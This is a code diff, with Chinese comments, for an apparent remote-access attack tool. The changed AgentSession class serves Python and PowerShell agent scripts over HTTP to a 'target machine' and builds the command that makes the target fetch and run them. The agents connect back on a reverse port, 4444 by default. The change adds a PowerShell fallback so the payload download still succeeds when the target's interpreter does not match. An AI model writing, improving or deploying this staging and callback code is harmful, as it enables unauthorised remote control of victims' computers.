@@ -56,15 +56,22 @@ class AgentSession(object):
         else:
             http_port = free_port(self.want_http, self.bind, span=1)
             rev = free_port(rev or 4444, self.bind, span=1)
+        # 两份脚本都准备好：Python 模式的启动链末尾有 PowerShell 兜底，
+        # 目标机解释器不对时它要能取到 PS 版脚本，否则兜底命令只会拿到 404。
+        py_script = build_py_script(srv_ip, rev)
+        ps_script = build_agent_script(srv_ip, rev)
         if self.mode == "python":
-            script = build_py_script(srv_ip, rev)
             self.script_path = "/agent.py"
+            extra = {"/agent.ps1": ps_script}
+            script = py_script
         else:
-            script = build_agent_script(srv_ip, rev)
             self.script_path = "/agent.ps1"
+            extra = {}
+            script = ps_script
         try:
             self.script_srv = ScriptServer(self.bind, http_port, script,
-                                           self.script_path).start()
+                                           self.script_path, extra_paths=extra,
+                                           on_log=self._srv_log).start()
             self.http_port = self.script_srv.port
         except OSError as exc:
             self.error = "脚本 HTTP 端口 %d 不可用: %s" % (http_port, exc)
@@ -89,8 +96,15 @@ class AgentSession(object):
         """按当前模式生成在目标机拉起 Agent 的命令行。"""
         if self.mode == "python":
             return build_py_cmd3(srv_ip, self.http_port, self.interp,
-                                 self.script_path)
+                                 self.script_path, ps_path="/agent.ps1")
         return build_agent_cmd3(srv_ip, self.http_port, self.script_path)
+
+    def _srv_log(self, text, tag="info"):
+        """脚本下载日志（HTTP 线程回调）：交给上层切回主线程再写界面。"""
+        try:
+            self.on_log(text, tag)
+        except Exception:
+            pass
 
     def _on_agent(self, agent):
         self.agent = agent
